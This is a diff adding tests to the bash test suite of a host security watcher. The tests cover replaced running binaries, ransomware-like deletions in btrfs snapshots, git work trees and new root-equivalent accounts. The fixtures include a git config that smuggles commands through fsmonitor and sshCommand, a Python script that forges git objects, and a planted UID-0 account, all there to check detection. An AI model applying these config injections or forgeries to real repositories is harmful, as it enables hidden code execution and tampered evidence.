@@ -641,12 +996,14 @@ proc 902 /var/tmp/watch-glob
 proc 903 /tmp/x
 proc 904 /usr/libexec/amethystora-connect 'mnt:[4026539999]'
 proc 905 '/usr/libexec/amethystora-connect (deleted)'
+proc 907 /usr/libexec/gnome-remote-desktop-daemon
 export AMETHYSTORA_WATCH_PROC="${T}/proc"
 echo "LISTENERS=on" >>"${AMETHYSTORA_SECURITY_CONF}"
 before="$(wc -l <"${HISTORY}")"
 PATH="${T}/ss-bin:${PATH}" timeout 120 "${WATCH}" >/dev/null || fail "the run with listeners failed"
 FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "listeners")')"
-jq -se 'length == 6
+jq -se 'length == 7
+    and any(.[]; .level == "quiet" and .allow == "gnome-remote-de 3390" and .allowed == "yes")
     and any(.[]; .allow == "wa\\*tch 4445")
     and any(.[]; .level == "quiet" and .allow == "amethystora-con 1740" and .allowed == "yes")
     and any(.[]; .level == "normal" and .allow == "amethystora-con 1716")
@@ -990,7 +1347,65 @@ PIDS=($!)
 timeout 120 "${WATCH}" >/dev/null || fail "the second run reading processes failed"
 kill "${PIDS[@]}" 2>/dev/null || true
 tail -n +"$((before + 1))" "${HISTORY}" | grep -q '"key":"processes"' && fail "the same program was said twice"
-rm -rf "${P}" /var/tmp/claude
+# A running program whose file was replaced after it started is recorded only where a build writes its output, as the
+# project it came from shows: a Cargo.toml the snapshot taken before the program started already had. The same names
+# with no such project, under Downloads, or a program copied over in ~/.local/bin, are said.
+B=/var/home/zed
+OLD="${R}/var/home/.snapshots/2026-01-01_0000/zed"
+NEW="${R}/var/home/.snapshots/$(date -d '-1 hour' +%F_%H00)/zed"
+mkdir -p "${B}/proj/target/debug" "${B}/fake/target/debug" "${B}/Downloads/target/debug" "${B}/.local/bin" \
+    "${B}/other/target/debug" "${B}/young/target/debug" "${OLD}/proj" "${OLD}/Downloads" "${OLD}/other" "${NEW}/young"
+for dir in "${OLD}/proj" "${OLD}/Downloads" "${NEW}/young"; do
+    printf '[package]\nname = "app"\n' >"${dir}/Cargo.toml"
+    touch "${dir}/Cargo.lock"
+done
+printf '[package]\nname = "something-else"\n' >"${OLD}/other/Cargo.toml"
+touch "${OLD}/other/Cargo.lock"
+n=0
+PIDS=()
+for file in "${B}/proj/target/debug/app" "${B}/fake/target/debug/app" "${B}/Downloads/target/debug/app" "${B}/.local/bin/tool" \
+    "${B}/other/target/debug/app" "${B}/young/target/debug/app"; do
+    n=$((n + 1))
+    cp /usr/bin/sleep "${file}" && printf '%s' "a${n}" >>"${file}"
+    "${file}" "$((310 + n))" &
+    PIDS+=($!)
+done
+sleep 1.2
+for file in "${B}/proj/target/debug/app" "${B}/fake/target/debug/app" "${B}/Downloads/target/debug/app" "${B}/.local/bin/tool" \
+    "${B}/other/target/debug/app" "${B}/young/target/debug/app"; do
+    cp "${file}" "${file}.new" && printf 'c' >>"${file}.new" && mv "${file}.new" "${file}"
+done
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with programs replaced while they run failed"
+kill "${PIDS[@]}" 2>/dev/null || true
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "processes")')"
+jq -se 'length == 6
+    and ([.[] | select(.level == "quiet")] | length == 1)
+    and any(.[]; .level == "quiet" and (.text | startswith("A program runs from a file that was deleted since: /var/home/zed/proj/target/debug/app, and a new file is in its place")))
+    and any(.[]; .level == "normal" and (.text | startswith("A program runs from a file that was deleted since: /var/home/zed/fake/target/debug/app (process")))
+    and any(.[]; .level == "normal" and (.text | startswith("A program runs from a file that was deleted since: /var/home/zed/Downloads/target/debug/app (process")))
+    and any(.[]; .level == "normal" and (.text | startswith("A program runs from a file that was deleted since: /var/home/zed/.local/bin/tool (process")))' \
+    <<<"${FOUND}" >/dev/null || fail "programs replaced while they run: ${FOUND}"
+rm -rf "${B}" "${R}/var/home/.snapshots"
+# A program in /var/tmp is said, in a folder only its owner can write to (mktemp -d) as in one everybody may write in:
+# once for what it is
+mkdir -m 0700 /var/tmp/watch-own && mkdir -m 1777 /var/tmp/watch-shared
+cp /usr/bin/sleep /var/tmp/watch-own/prog && printf 'd' >>/var/tmp/watch-own/prog
+cp /usr/bin/sleep /var/tmp/watch-shared/prog && printf 'e' >>/var/tmp/watch-shared/prog
+PIDS=()
+/var/tmp/watch-own/prog 312 &
+PIDS+=($!)
+/var/tmp/watch-shared/prog 313 &
+PIDS+=($!)
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with programs in /var/tmp failed"
+kill "${PIDS[@]}" 2>/dev/null || true
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "processes")')"
+jq -se 'length == 2 and all(.[]; .level == "normal")
+    and any(.[]; .text | startswith("A program runs from a folder where downloads and temporary files land: /var/tmp/watch-own/prog (process"))
+    and any(.[]; .text | startswith("A program runs from a folder where downloads and temporary files land: /var/tmp/watch-shared/prog (process"))' \
+    <<<"${FOUND}" >/dev/null || fail "programs in /var/tmp: ${FOUND}"
+rm -rf "${P}" /var/tmp/claude /var/tmp/watch-own /var/tmp/watch-shared
 unset AMETHYSTORA_WATCH_SYSTEMCTL AMETHYSTORA_WATCH_ACCOUNTS
 
 # --- Programs in the kernel's BPF, from a stand-in bpftool ------------------------------------------------
@@ -1075,6 +1490,205 @@ jq -se 'length == 1 and .[0].account == "dave" and .[0].level != "critical"
     fail "a folder left out of the snapshots: ${FOUND}"
 rm -f "${R}/etc/amethystora/snapshot-excludes"
 
+# A folder btrfs send moves out of the way under a temporary name before deleting what is in it is counted for its
+# account by the name it had, never as a home called o400-1-0; files deleted and written again under the same names (a
+# build) were replaced, not deleted; and Homebrew's prefix, a package manager's, is not counted
+mkdir -p "${S}/2026-10-10_1500"
+{
+    echo 'snapshot        ./2026-10-10_1500               uuid=4 transid=12 parent_uuid=3 parent_transid=11'
+    echo 'rename          ./2026-10-10_1500/erin/Letters  dest=./2026-10-10_1500/o400-1-0'
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1500/o400-1-0/l${i}"; done
+    echo 'rmdir           ./2026-10-10_1500/o400-1-0'
+    echo 'rename          ./2026-10-10_1500/frank/src/app/out dest=./2026-10-10_1500/o401-1-0'
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1500/o401-1-0/x${i}"; done
+    for i in $(seq 1 350); do
+        echo "unlink          ./2026-10-10_1500/frank/src/app/lib${i}.so"
+        echo "mkfile          ./2026-10-10_1500/o$((500 + i))-1-0"
+        echo "rename          ./2026-10-10_1500/o$((500 + i))-1-0 dest=./2026-10-10_1500/frank/src/app/lib${i}.so"
+    done
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1500/linuxbrew/.linuxbrew/Cellar/tool/1.0/f${i}"; done
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run reading snapshots with folders moved out of the way failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "snapshot-watch")')"
+jq -se 'length == 2 and all(.[]; .level == "critical")
+    and any(.[]; .account == "erin" and (.text | startswith("350 files were deleted from erin")))
+    and any(.[]; .account == "frank" and (.text | startswith("350 files were deleted from frank")))' <<<"${FOUND}" >/dev/null ||
+    fail "folders moved out of the way, files replaced, a package manager's prefix: ${FOUND}"
+
+# Files gone from a git work tree whose commit the newer snapshot's repository still holds (a checkout, a worktree taken
+# away) are git's to give back: recorded, by each file's name in that commit's tree. A .git made in a folder to look like
+# a repository holds no commit, and the files are counted; so are a repository's own files in an hour that wrote as many
+# new ones, which is what ransomware does
+G="${T}/git"
+mkdir -p "${G}/proj/src"
+for i in $(seq 1 350); do echo "${i}" >"${G}/proj/src/f${i}"; done
+git_quiet() { env -i HOME="${T}" PATH=/usr/bin GIT_CONFIG_NOSYSTEM=1 git -c user.name=t -c user.email=t@t -c safe.directory='*' "$@" >/dev/null 2>&1; }
+git_quiet -C "${G}/proj" init -q -b main && git_quiet -C "${G}/proj" add -A && git_quiet -C "${G}/proj" commit -q -m one ||
+    fail "the test's repository could not be made"
+git_quiet -C "${G}/proj" worktree add -q -b side "${G}/wt" || fail "the test's worktree could not be made"
+# Its configuration asks git to run a command (fsmonitor, sshCommand, a promisor remote to fetch from): git reads the
+# snapshot's objects only, from a repository of the watcher's own, so none of it runs
+for snap in 2026-10-10_1500 2026-10-10_1600; do
+    mkdir -p "${S}/${snap}/grace/proj"
+    cp -a "${G}/proj/.git" "${S}/${snap}/grace/proj/.git"
+    printf '[core]\n\tfsmonitor = "touch %s/pwned"\n\tsshCommand = "touch %s/pwned"\n[extensions]\n\tpartialClone = origin\n[remote "origin"]\n\tpromisor = true\n\turl = ssh://example.invalid/x\n' \
+        "${T}" "${T}" >>"${S}/${snap}/grace/proj/.git/config"
+done
+mkdir -p "${S}/2026-10-10_1500/grace/wt" "${S}/2026-10-10_1500/henry/Documents/.git" "${S}/2026-10-10_1600/henry"
+cp -a "${G}/proj/src" "${S}/2026-10-10_1500/grace/proj/src"
+cp -a "${G}/wt/src" "${S}/2026-10-10_1500/grace/wt/src"
+echo "gitdir: /var/home/grace/proj/.git/worktrees/wt" >"${S}/2026-10-10_1500/grace/wt/.git"
+# ...and a repository whose commit names each file with nothing in it: the names are there, the content is not
+mkdir -p "${G}/olga/Documents" "${S}/2026-10-10_1500/olga/Documents" "${S}/2026-10-10_1600/olga/Documents"
+for i in $(seq 1 350); do echo "letter ${i}" >"${S}/2026-10-10_1500/olga/Documents/l${i}"; done
+git_quiet -C "${G}/olga/Documents" init -q -b main
+EMPTY="$(env -i HOME="${T}" PATH=/usr/bin git -C "${G}/olga/Documents" hash-object -w --stdin </dev/null)"
+for i in $(seq 1 350); do git_quiet -C "${G}/olga/Documents" update-index --add --cacheinfo "100644,${EMPTY},l${i}"; done
+git_quiet -C "${G}/olga/Documents" commit -q -m names || fail "the test's repository of names could not be made"
+for snap in 2026-10-10_1500 2026-10-10_1600; do cp -a "${G}/olga/Documents/.git" "${S}/${snap}/olga/Documents/.git"; done
+# ...and one whose objects are forged: each under the id of a file's true content, with the right size and other bytes,
+# which git hands out without checking
+mkdir -p "${G}/pia/Documents" "${S}/2026-10-10_1500/pia/Documents" "${S}/2026-10-10_1600/pia/Documents"
+for i in $(seq 1 350); do echo "note ${i}" >"${S}/2026-10-10_1500/pia/Documents/n${i}"; done
+git_quiet -C "${G}/pia/Documents" init -q -b main
+TREE="$(python3 -I - "${G}/pia/Documents/.git/objects" "${S}/2026-10-10_1500/pia/Documents" <<'PY' |
+import hashlib, os, sys, zlib
+objects, tree = sys.argv[1], sys.argv[2]
+for name in sorted(os.listdir(tree)):
+    data = open(os.path.join(tree, name), "rb").read()
+    oid = hashlib.sha1(b"blob %d\0" % len(data) + data).hexdigest()
+    os.makedirs(os.path.join(objects, oid[:2]), exist_ok=True)
+    with open(os.path.join(objects, oid[:2], oid[2:]), "wb") as out:
+        out.write(zlib.compress(b"blob %d\0" % len(data) + b"X" * len(data)))
+    print("100644 blob %s\t%s" % (oid, name))
+PY
+    env -i HOME="${T}" PATH=/usr/bin git -C "${G}/pia/Documents" mktree --missing)"
+FORGED="$(env -i HOME="${T}" PATH=/usr/bin git -c user.name=t -c user.email=t@t -C "${G}/pia/Documents" commit-tree "${TREE}" -m forged)"
+git_quiet -C "${G}/pia/Documents" update-ref refs/heads/main "${FORGED}" || fail "the test's repository of forged objects could not be made"
+for snap in 2026-10-10_1500 2026-10-10_1600; do cp -a "${G}/pia/Documents/.git" "${S}/${snap}/pia/Documents/.git"; done
+chmod -R a+rX "${S}"
+{
+    echo 'snapshot        ./2026-10-10_1600               uuid=5 transid=13 parent_uuid=4 parent_transid=12'
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1600/grace/proj/src/f${i}"; done
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1600/grace/wt/src/f${i}"; done
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1600/henry/Documents/d${i}"; done
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1600/olga/Documents/l${i}"; done
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1600/pia/Documents/n${i}"; done
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run reading snapshots with git work trees failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "snapshot-watch")')"
+jq -se 'length == 4
+    and any(.[]; .account == "pia" and .level == "critical" and (.text | startswith("350 files were deleted from pia")))
+    and any(.[]; .account == "grace" and .level == "quiet" and (.text | startswith("700 files left git work trees in grace")))
+    and any(.[]; .account == "henry" and .level == "critical" and (.text | startswith("350 files were deleted from henry")))
+    and any(.[]; .account == "olga" and .level == "critical" and (.text | startswith("350 files were deleted from olga")))' \
+    <<<"${FOUND}" >/dev/null || fail "files gone from git work trees, a .git made to look like one, and a commit of names: ${FOUND}"
+[[ -e "${T}/pwned" ]] && fail "git ran what a snapshot's repository configured"
+mkdir -p "${S}/2026-10-10_1700/grace/proj"
+cp -a "${G}/proj/.git" "${S}/2026-10-10_1700/grace/proj/.git"
+chmod -R a+rX "${S}"
+{
+    echo 'snapshot        ./2026-10-10_1700               uuid=6 transid=14 parent_uuid=5 parent_transid=13'
+    for i in $(seq 1 350); do
+        echo "unlink          ./2026-10-10_1700/grace/proj/src/f${i}"
+        echo "update_extent   ./2026-10-10_1700/grace/proj/src/f${i}.locked offset=0 len=4096"
+    done
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run reading snapshots with a repository's files encrypted failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "snapshot-watch" and .level == "critical")')"
+jq -se 'any(.[]; .account == "grace" and (.text | startswith("350 files were deleted from grace")))' <<<"${FOUND}" >/dev/null ||
+    fail "a repository's files replaced by as many new ones: ${FOUND}"
+
+# A run cut short while it compares snapshots (a time limit) compares the same ones again: what it read is not lost
+mkdir -p "${S}/2026-10-10_1800/ivan"
+{
+    echo 'snapshot        ./2026-10-10_1800               uuid=7 transid=15 parent_uuid=6 parent_transid=14'
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1800/ivan/Notes/n${i}"; done
+} >"${T}/dump"
+printf '#!/usr/bin/bash\n[[ -e "%s/btrfs-hang" ]] && sleep 60\n[[ "$1" == receive ]] && cat "%s/dump"\nexit 0\n' "${T}" "${T}" >"${T}/btrfs"
+touch "${T}/btrfs-hang"
+timeout 5 "${WATCH}" >/dev/null 2>&1 && fail "a run that cannot end ended"
+rm -f "${T}/btrfs-hang"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run after one cut short while comparing snapshots failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -e 'select(.key == "snapshot-watch" and .account == "ivan" and .level == "critical")' >/dev/null ||
+    fail "the snapshots a run that was cut short compared were not compared again"
+printf '#!/usr/bin/bash\n[[ "$1" == receive ]] && cat "%s/dump"\nexit 0\n' "${T}" >"${T}/btrfs"
+
+# A run that started and never finished is said when the next one starts; after two such, the snapshots they could not
+# get through are passed over (said, and the compared one moved past them), so that the watcher cannot stay stuck
+mkdir -p "${S}/2026-10-10_1850/ivan"
+{
+    echo 'snapshot        ./2026-10-10_1850               uuid=71 transid=151 parent_uuid=7 parent_transid=15'
+    for i in $(seq 1 350); do echo "unlink          ./2026-10-10_1850/ivan/Old/o${i}"; done
+} >"${T}/dump"
+date +%s >"${R}/var/lib/amethystora/security/run-started"
+echo 0 >"${R}/var/lib/amethystora/security/run-finished"
+echo 1 >"${R}/var/lib/amethystora/security/unfinished"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run after two that did not finish failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}")"
+jq -se 'any(.[]; .level == "critical" and (.text | startswith("The security watcher could not finish its last 2 run(s)")))
+    and any(.[]; .key == "snapshot-watch" and .level == "critical" and (.text | test("were not compared")))
+    and all(.[]; (.text | test("deleted from ivan")) | not)' <<<"${FOUND}" >/dev/null ||
+    fail "runs that did not finish: ${FOUND}"
+[[ "$(cat "${R}/var/lib/amethystora/security/snapshot.checkpoint")" == 2026-10-10_1850 ]] ||
+    fail "the snapshots two runs could not get through were not passed over"
+# Small files rewritten smaller (an app's state, a cache) are not files destroyed
+mkdir -p "${S}/2026-10-10_1850/lisa/State" "${S}/2026-10-10_1855/lisa/State"
+for i in $(seq 1 320); do
+    head -c 600 < <(yes "{\"key\": \"value ${i}\"}") >"${S}/2026-10-10_1850/lisa/State/s${i}.json"
+    echo '{}' >"${S}/2026-10-10_1855/lisa/State/s${i}.json"
+done
+{
+    echo 'snapshot        ./2026-10-10_1855               uuid=72 transid=152 parent_uuid=71 parent_transid=151'
+    for i in $(seq 1 320); do echo "truncate        ./2026-10-10_1855/lisa/State/s${i}.json size=3"; done
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with small files rewritten failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .account == "lisa" and .level == "critical")' >/dev/null &&
+    fail "small files rewritten smaller were taken for files destroyed"
+[[ -e "${R}/var/lib/amethystora/security/unfinished" ]] && fail "runs that finished did not start the count again"
+# A folder moved into a cache is gone from where it counted (a wipe in two steps, the deletion an hour later not counted)
+mkdir -p "${S}/2026-10-10_1855/jane/Documents" "${S}/2026-10-10_1900/jane/.cache/D"
+for i in $(seq 1 350); do echo "d${i}" >"${S}/2026-10-10_1855/jane/Documents/d${i}"; done
+{
+    echo 'snapshot        ./2026-10-10_1900               uuid=8 transid=16 parent_uuid=7 parent_transid=15'
+    echo 'rename          ./2026-10-10_1900/jane/Documents dest=./2026-10-10_1900/jane/.cache/D'
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a folder moved into a cache failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "snapshot-watch" and .account == "jane" and .level == "critical"
+    and (.text | startswith("350 files were deleted from jane")))' >/dev/null || fail "a folder moved into a cache was not counted"
+# A repository whose files were counted as git's (grace's, above) taken away itself is critical
+mkdir -p "${S}/2026-10-10_2000/grace"
+{
+    echo 'snapshot        ./2026-10-10_2000               uuid=9 transid=17 parent_uuid=8 parent_transid=16'
+    echo 'unlink          ./2026-10-10_2000/grace/proj/.git/HEAD'
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with a repository taken away failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "snapshot-watch" and .account == "grace" and .level == "critical"
+    and (.text | startswith("The git repository ~grace/proj was deleted")))' >/dev/null ||
+    fail "a repository taken away after its files were counted as its own was not said"
+# Readable files emptied or filled with zeros are destroyed as surely as encrypted ones
+mkdir -p "${S}/2026-10-10_2000/kate/Docs" "${S}/2026-10-10_2100/kate/Docs"
+for i in $(seq 1 320); do
+    head -c 5000 < <(yes "plain text line ${i}") >"${S}/2026-10-10_2000/kate/Docs/k${i}.txt"
+    if ((i % 2)); then : >"${S}/2026-10-10_2100/kate/Docs/k${i}.txt"; else head -c 5000 /dev/zero >"${S}/2026-10-10_2100/kate/Docs/k${i}.txt"; fi
+done
+{
+    echo 'snapshot        ./2026-10-10_2100               uuid=10 transid=18 parent_uuid=9 parent_transid=17'
+    for i in $(seq 1 320); do echo "truncate        ./2026-10-10_2100/kate/Docs/k${i}.txt size=0"; done
+} >"${T}/dump"
+before="$(wc -l <"${HISTORY}")"
+timeout 300 "${WATCH}" >/dev/null || fail "the run with files emptied failed"
+tail -n +"$((before + 1))" "${HISTORY}" | jq -se 'any(.[]; .key == "snapshot-watch" and .account == "kate" and .level == "critical"
+    and (.text | test("went from readable to random or empty")))' >/dev/null || fail "files emptied or zeroed were not said"
+
 # --- Polkit's questions in the journal ----------------------------------------------------------------------
 
 # A Vault question given up after a wrong password counts against that account, three of them make a finding; a Cancel does not
@@ -1138,6 +1752,326 @@ SWEPT="$(cat "${R}/var/lib/amethystora/security/setuid.list")"
 /var/home/alice/bin/kept
 /var/home/alice/src/app/target/kept" ]] || fail "the setuid sweep found: ${SWEPT}"
 echo "SETUID_SWEEP=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+
+# --- Who can log in, chains of steps, what is said once, and how often --------------------------------------------
+
+# Nothing but the accounts and the settings, which the first run records: root's password, a system account with no
+# shell, an empty docker group
+cat >"${AMETHYSTORA_SECURITY_CONF}" <<'EOF'
+AUDIT_LOG=off
+HARDENING=on
+JOURNAL=off
+LISTENERS=off
+IMAGE_DRIFT=off
+SETUID_SWEEP=off
+REPORT_ALERTS=off
+USER_PATHS=off
+NETWORK=off
+IDENTITY=on
+CHAINS=on
+WALK_AWAY=off
+EOF
+rm -f "${R}/var/lib/amethystora/security/identity-seen" "${R}/var/lib/amethystora/security/held-admins"*
+cp "${R}/etc/passwd" "${T}/passwd.before"
+printf 'root:x:0:0::/root:/bin/bash\ndaemon:x:2:2::/:/usr/sbin/nologin\n' >>"${R}/etc/passwd"
+printf 'root:$6$one$KqOldHashXyz:20000:0:99999:7:::\ndaemon:*:20000:0:99999:7:::\n' >"${R}/etc/shadow"
+printf 'wheel:x:10:alice\ndocker:x:981:\n' >"${R}/etc/group"
+timeout 120 "${WATCH}" >/dev/null || fail "the first run reading the accounts failed"
+timeout 120 "${WATCH}" >/dev/null || fail "the second run reading the accounts failed"
+# A new account and a new administrator from a part set to record: recorded, and still steps of a chain, which is said
+# (record keeps a part quiet, not the chains it is a step of)
+echo "IDENTITY=record" >>"${AMETHYSTORA_SECURITY_CONF}"
+echo "eve:x:4601:4601::/var/home/eve:/bin/bash" >>"${R}/etc/passwd"
+printf 'wheel:x:10:alice,eve\ndocker:x:981:\n' >"${R}/etc/group"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with an account recorded failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "identity" or .key == "chains")')"
+jq -se 'length == 3 and all(.[] | select(.key == "identity"); .level == "quiet" and .account == "eve")
+    and any(.[]; .text == "A new account can log in: eve (UID 4601)")
+    and any(.[]; .text == "eve became an administrator (a member of wheel)")
+    and any(.[]; .key == "chains" and .level == "normal" and .account == "eve")' <<<"${FOUND}" >/dev/null ||
+    fail "an account recorded, and the chain of it: ${FOUND}"
+# Said, the same two steps are a chain; a new account with UID 0 is critical. One notification at a time, at most once an
+# hour unless something is critical: the first is told, the next waits and goes with the critical one
+echo "IDENTITY=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+export AMETHYSTORA_WATCH_PACE=3600
+echo "frank:x:4602:4602::/var/home/frank:/bin/bash" >>"${R}/etc/passwd"
+printf 'wheel:x:10:alice,eve,frank\ndocker:x:981:\n' >"${R}/etc/group"
+rm -f "${T}/notified" "${R}/var/lib/amethystora/security/held-admins"*
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with an account said failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "identity" or .key == "chains")')"
+jq -se 'length == 3 and all(.[]; .level == "normal" and .account == "frank")
+    and any(.[]; .key == "chains" and (.text | test("Persistence .identity.") and test("Privilege Escalation .identity.")))' \
+    <<<"${FOUND}" >/dev/null || fail "an account said, and the chain of it: ${FOUND}"
+grep -q "frank" "${T}/notified" || fail "the first notification of the hour was not told"
+rm -f "${T}/notified"
+echo "grace:x:4603:4603::/var/home/grace:/bin/bash" >>"${R}/etc/passwd"
+timeout 120 "${WATCH}" >/dev/null || fail "the run within the hour failed"
+[[ -e "${T}/notified" ]] && fail "a second notification within the hour: $(cat "${T}/notified")"
+grep -q "grace" "${R}/var/log/amethystora-security-events.new" || fail "what waits is not in the unread list"
+echo "toor:x:0:0::/root:/bin/bash" >>"${R}/etc/passwd"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a critical finding failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "identity")')"
+jq -se 'length == 2 and all(.[]; .level == "critical" and .account == "toor")
+    and any(.[]; .text == "The account toor has UID 0: it is root under another name")' <<<"${FOUND}" >/dev/null ||
+    fail "an account with UID 0: ${FOUND}"
+# (it shows the first two, the new ones first, and counts the one that waited)
+grep -qx critical "${T}/notified" && grep -q "toor" "${T}/notified" ||
+    fail "a critical finding was not told at once: $(cat "${T}/notified" 2>/dev/null)"
+grep -qx 3 "${T}/notified" || fail "the notification does not count what waited: $(cat "${T}/notified")"
+[[ -s "${R}/var/lib/amethystora/security/held-admins" ]] && fail "what waited was not sent with the critical finding"
+export AMETHYSTORA_WATCH_PACE=0
+# What the account tools do quietly is said by what it made: root's password changed (never the password itself), a
+# system account given a shell, an account added to docker's group; and a change to the accounts is said every time,
+# never quiet as a repeat (frank's account gone and back)
+sed -i 's/^root:\$6\$one\$KqOldHashXyz:/root:$6$two$RwNewHashXyz:/' "${R}/etc/shadow"
+sed -i 's#^daemon:x:2:2::/:/usr/sbin/nologin$#daemon:x:2:2::/:/bin/bash#' "${R}/etc/passwd"
+printf 'wheel:x:10:alice,eve,frank\ndocker:x:981:alice\n' >"${R}/etc/group"
+sed -i '/^frank:/d' "${R}/etc/passwd"
+# An empty shell field is /bin/sh: that account can log in
+echo "nosh:x:4604:4604::/var/home/nosh:" >>"${R}/etc/passwd"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run without frank failed"
+echo "frank:x:4602:4602::/var/home/frank:/bin/bash" >>"${R}/etc/passwd"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with frank again failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "identity")')"
+jq -se 'any(.[]; .level == "normal" and .text == "The password of root changed")
+    and any(.[]; .level == "normal" and .text == "The account daemon (UID 2) can now log in, with a shell")
+    and any(.[]; .level == "normal" and (.text | startswith("alice was added to the group docker")))
+    and any(.[]; .level == "normal" and .text == "A new account can log in: frank (UID 4602)")
+    and any(.[]; .level == "normal" and .text == "A new account can log in: nosh (UID 4604)")
+    and all(.[]; (.text | test("KqOldHash|RwNewHash")) | not)' <<<"${FOUND}" >/dev/null || fail "what the account tools made: ${FOUND}"
+grep -rq 'RwNewHash' "${R}/var/lib/amethystora/security" && fail "a password hash was kept"
+# The same finding of another part is recorded and marked a repeat, not said: a setting changed back and again
+echo "WALK_AWAY=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a setting changed failed"
+echo "WALK_AWAY=off" >>"${AMETHYSTORA_SECURITY_CONF}"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a setting changed back failed"
+echo "WALK_AWAY=on" >>"${AMETHYSTORA_SECURITY_CONF}"
+rm -f "${T}/notified"
+before="$(wc -l <"${HISTORY}")"
+timeout 120 "${WATCH}" >/dev/null || fail "the run with a setting changed again failed"
+FOUND="$(tail -n +"$((before + 1))" "${HISTORY}" | jq -c 'select(.key == "settings")')"
+jq -se 'length == 1 and .[0].level == "quiet" and .[0].repeat == "yes" and (.[0].text | test("WALK_AWAY changed from off to on"))' \
+    <<<"${FOUND}" >/dev/null || fail "a finding said twice: ${FOUND}"
+[[ -e "${T}/notified" ]] && fail "a repeat was told: $(cat "${T}/notified")"
+cp "${T}/passwd.before" "${R}/etc/passwd"
+rm -f "${R}/etc/group" "${R}/etc/shadow"
+
+# --- How the watcher reads a sentence, a startup file and a fingerprint ---------------------------------------------
+
+# The watcher's own functions, alone, against stand-ins
+fn() { sed -n "/^$1() {/,/^}/p" "${WATCH}"; }
+U="${T}/units"
+mkdir -p "${U}/root/var/home/una/.ssh" "${U}/state"
+units() {
+    {
+        # As the watcher runs them
+        echo "set -uo pipefail"
+        echo "ROOT=${U}/root STATE=${U}/state NOW=\$(date +%s)"
+        grep -E '^(STARTUP_SEEN|STARTUP_CRITICAL|STARTUP_HARMLESS|SSH_ENTRY_FILES|VAULT_SSH_SOCKET|NEVER_REPEAT|PRIVILEGED_GROUPS|GIT_TREES)=' "${WATCH}"
+        for name in plain_head home_file unchanged_since ssh_key_file vault_as_written persistence_routine startup_lines \
+            startup_remember startup_judge fingerprint read_identity startup_line_hashes audit_events git_tree; do
+            fn "${name}"
+        done
+        cat
+    } | bash 2>&1
+}
+# Removing a mask or an autostart entry starts something again, and is said; removing a key in ~/.ssh is not
+out="$(units <<'EOF'
+persistence_routine "una successfully deleted /var/home/una/.config/systemd/user/foo.service using /usr/bin/rm" "${NOW}" && echo routine || echo said
+persistence_routine "una successfully deleted /var/home/una/.config/autostart/x.desktop using /usr/bin/rm" "${NOW}" && echo routine || echo said
+persistence_routine "una successfully deleted /var/home/una/.ssh/old_key using /usr/bin/rm" "${NOW}" && echo routine || echo said
+EOF
+)"
+[[ "${out}" == $'said\nsaid\nroutine' ]] || fail "removals that start something again: ${out}"
+# Lines that dotfiles have for good reasons are not critical; lines that download and run, or take sudo's place, are
+cat >"${U}/root/var/home/una/.bashrc" <<'EOF'
+alias sudo='sudo '
+alias ssh='kitty +kitten ssh'
+export LD_LIBRARY_PATH=/usr/local/cuda/lib64:$LD_LIBRARY_PATH
+source ~/.cache/wal/colors-tty.sh
